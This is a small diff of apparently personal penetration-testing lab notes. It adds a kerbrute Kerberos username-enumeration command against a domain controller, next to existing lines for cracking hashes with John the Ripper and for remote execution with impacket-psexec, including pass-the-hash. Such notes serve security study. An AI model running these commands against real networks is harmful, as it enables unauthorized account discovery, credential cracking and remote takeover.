@@ -136,6 +136,8 @@ or  when you don't have user info
  
  john --wordlist=/usr/share/wordlists/rockyou.txt admin.txt  to crack hash
   
+kerbrute  -domain hokkaido-aerospace.com -dc-ip 192.168.184.40 -users /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 100
+
 impacket-psexec <domain>/administrator:"<password>"@192.168.246.189
 impacket-psexec -hashes 000000000000000000000000000000000:8d7a47a6f9f66b97b1bae4178747494 joe@172.16.206.11
 
